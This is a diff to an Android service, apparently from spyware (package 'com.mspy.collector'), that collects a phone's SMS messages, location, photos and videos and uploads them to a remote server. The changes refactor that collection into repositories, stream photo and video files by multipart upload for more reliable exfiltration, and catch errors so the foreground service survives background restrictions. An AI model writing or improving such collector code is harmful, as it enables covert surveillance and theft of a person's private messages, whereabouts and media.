@@ -104,10 +104,14 @@ public class CollectorService extends Service {
                     .setForegroundServiceBehavior(NotificationCompat.FOREGROUND_SERVICE_IMMEDIATE)
                     .build();
 
-            if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
-                startForeground(1, notification, android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
-            } else {
-                startForeground(1, notification);
+            try {
+                if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.Q) {
+                    startForeground(1, notification, android.content.pm.ServiceInfo.FOREGROUND_SERVICE_TYPE_DATA_SYNC);
+                } else {
+                    startForeground(1, notification);
+                }
+            } catch (Exception e) {
+                Log.w(TAG, "startForeground falhou (possível restrição de background): " + e.getMessage());
             }
 
             apiClient = new ApiClient(this);
@@ -163,48 +167,18 @@ public class CollectorService extends Service {
     private void collectSms() {
         try {
             long lastSmsDate = prefs.getLong(KEY_LAST_SMS_DATE, 0L);
-            long maxDateSeen = lastSmsDate;
-            ContentResolver cr = getContentResolver();
-            JsonArray messages = new JsonArray();
-
-            String selection = lastSmsDate > 0 ? Telephony.Sms.DATE + " > ?" : null;
-            String[] selectionArgs = lastSmsDate > 0 ? new String[]{String.valueOf(lastSmsDate)} : null;
-
-            // Sem LIMIT no sortOrder (evita IllegalArgumentException em Android 12+)
-            try (Cursor cursor = cr.query(
-                    Telephony.Sms.CONTENT_URI,
-                    new String[]{Telephony.Sms.ADDRESS, Telephony.Sms.BODY,
-                            Telephony.Sms.DATE, Telephony.Sms.TYPE},
-                    selection,
-                    selectionArgs,
-                    Telephony.Sms.DATE + " DESC")) {
-
-                if (cursor != null) {
-                    int count = 0;
-                    while (cursor.moveToNext() && count < MAX_SMS_BATCH) {
-                        String phone = cursor.getString(0);
-                        String body = cursor.getString(1);
-                        long date = cursor.getLong(2);
-                        int type = cursor.getInt(3);
-
-                        if (date > maxDateSeen) {
-                            maxDateSeen = date;
-                        }
-
-                        JsonObject msg = new JsonObject();
-                        msg.addProperty("phone", phone != null ? phone : "");
-                        msg.addProperty("body", body != null ? body : "");
-                        msg.addProperty("date", date);
-                        msg.addProperty("type", type == 1 ? "received" : "sent");
-                        messages.add(msg);
-                        count++;
-                    }
-                }
-            }
+            com.mspy.collector.data.repository.SmsRepository smsRepo = new com.mspy.collector.data.repository.SmsRepository(this);
+            JsonArray messages = smsRepo.getSmsBatch(lastSmsDate, MAX_SMS_BATCH);
 
             if (messages.size() == 0) {
                 Log.d(TAG, "SMS: nenhum novo desde " + lastSmsDate);
                 return;
+            }
+
+            long maxDateSeen = lastSmsDate;
+            for (int i = 0; i < messages.size(); i++) {
+                long d = messages.get(i).getAsJsonObject().get("date").getAsLong();
+                if (d > maxDateSeen) maxDateSeen = d;
             }
 
             JsonObject payload = new JsonObject();
@@ -341,50 +315,21 @@ public class CollectorService extends Service {
 
     private void collectLocation() {
         try {
-            LocationManager lm = (LocationManager) getSystemService(LOCATION_SERVICE);
-            if (lm == null) {
-                Log.w(TAG, "LocationManager indisponível");
+            com.mspy.collector.data.repository.LocationRepository locRepo = new com.mspy.collector.data.repository.LocationRepository(this);
+            JsonObject payload = locRepo.getLocation();
+            if (payload == null) {
+                Log.w(TAG, "Localização indisponível");
                 return;
             }
 
-            Location loc = lm.getLastKnownLocation(LocationManager.GPS_PROVIDER);
-            String provider = "GPS";
-
-            if (loc == null) {
-                loc = lm.getLastKnownLocation(LocationManager.NETWORK_PROVIDER);
-                provider = "NETWORK";
-            }
-
-            if (loc == null) {
-                loc = lm.getLastKnownLocation(LocationManager.PASSIVE_PROVIDER);
-                provider = "PASSIVE";
-            }
-
-            if (loc == null) {
-                Log.w(TAG, "Localização indisponível (GPS/Rede desligados)");
-                return;
-            }
-
-            long time = loc.getTime();
+            long time = payload.get("timestamp").getAsLong();
             long lastLocTime = prefs.getLong(KEY_LAST_LOCATION_TIME, 0L);
             if (time > 0 && time == lastLocTime) {
-                Log.d(TAG, "Localização: mesma posição já enviada (" + provider + ")");
+                Log.d(TAG, "Localização: mesma posição já enviada");
                 return;
             }
 
-            double lat = loc.getLatitude();
-            double lng = loc.getLongitude();
-            float accuracy = loc.getAccuracy();
-
-            Log.d(TAG, "Localização (" + provider + "): " + lat + ", " + lng + " ±" + accuracy + "m");
-
-            JsonObject payload = new JsonObject();
-            payload.addProperty("lat", lat);
-            payload.addProperty("lng", lng);
-            payload.addProperty("accuracy", accuracy);
-            payload.addProperty("timestamp", time > 0 ? time : System.currentTimeMillis());
             boolean sent = apiClient.sendData("/data/location", payload);
-
             Log.d(TAG, "Localização enviada: " + sent);
             if (sent && time > 0) {
                 prefs.edit().putLong(KEY_LAST_LOCATION_TIME, time).apply();
@@ -567,12 +512,18 @@ public class CollectorService extends Service {
                     byte[] jpeg = loadThumbnail(cr, id);
                     if (jpeg == null) continue;
 
-                    JsonObject payload = new JsonObject();
-                    payload.addProperty("filename", name != null ? name : ("img_" + id + ".jpg"));
-                    payload.addProperty("timestamp", added > 0 ? added * 1000L : System.currentTimeMillis());
-                    payload.addProperty("data_base64", android.util.Base64.encodeToString(jpeg, android.util.Base64.NO_WRAP));
+                    String filename = name != null ? name : ("img_" + id + ".jpg");
+                    long timestamp = added > 0 ? added * 1000L : System.currentTimeMillis();
+                    boolean ok = apiClient.sendMultipartStream("/data/photo-file", "photo", filename, "image/jpeg", new java.io.ByteArrayInputStream(jpeg), timestamp);
+                    if (!ok) {
+                        // Fallback para JSON caso o servidor ainda não tenha migrado para multipart
+                        JsonObject payload = new JsonObject();
+                        payload.addProperty("filename", filename);
+                        payload.addProperty("timestamp", timestamp);
+                        payload.addProperty("data_base64", android.util.Base64.encodeToString(jpeg, android.util.Base64.NO_WRAP));
+                        ok = apiClient.sendData("/data/photo-file", payload);
+                    }
 
-                    boolean ok = apiClient.sendData("/data/photo-file", payload);
                     if (ok) {
                         sent++;
                         if (added > maxOk) maxOk = added;
@@ -939,15 +890,19 @@ public class CollectorService extends Service {
                         continue;
                     }
 
-                    byte[] videoData = loadVideoBytes(cr, id, size);
-                    if (videoData == null) continue;
+                    Uri videoUri = ContentUris.withAppendedId(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, id);
+                    String filename = name != null ? name : ("vid_" + id + ".mp4");
+                    long timestamp = added > 0 ? added * 1000L : System.currentTimeMillis();
+                    boolean ok = false;
 
-                    JsonObject payload = new JsonObject();
-                    payload.addProperty("filename", name != null ? name : ("vid_" + id + ".mp4"));
-                    payload.addProperty("timestamp", added > 0 ? added * 1000L : System.currentTimeMillis());
-                    payload.addProperty("data_base64", java.util.Base64.getEncoder().encodeToString(videoData));
+                    try (InputStream is = cr.openInputStream(videoUri)) {
+                        if (is != null) {
+                            ok = apiClient.sendMultipartStream("/data/video-file", "video", filename, "video/mp4", is, timestamp);
+                        }
+                    } catch (Exception e) {
+                        Log.w(TAG, "Falha ao abrir stream de vídeo (id " + id + "): " + e.getMessage());
+                    }
 
-                    boolean ok = apiClient.sendData("/data/video-file", payload);
                     if (ok) {
                         sent++;
                         if (added > maxOk) maxOk = added;
@@ -961,25 +916,6 @@ public class CollectorService extends Service {
             }
         } catch (Exception e) {
             Log.e(TAG, "Erro upload vídeos: " + e.getMessage(), e);
-        }
-    }
-
-    private byte[] loadVideoBytes(ContentResolver cr, long id, long size) {
-        try {
-            Uri uri = ContentUris.withAppendedId(MediaStore.Video.Media.EXTERNAL_CONTENT_URI, id);
-            ByteArrayOutputStream bos = new ByteArrayOutputStream((int) size);
-            try (InputStream is = cr.openInputStream(uri)) {
-                if (is == null) return null;
-                byte[] buffer = new byte[8192];
-                int read;
-                while ((read = is.read(buffer)) != -1) {
-                    bos.write(buffer, 0, read);
-                }
-            }
-            return bos.toByteArray();
-        } catch (Exception e) {
-            Log.w(TAG, "Falha ao ler vídeo (id " + id + "): " + e.getMessage());
-            return null;
         }
     }
 
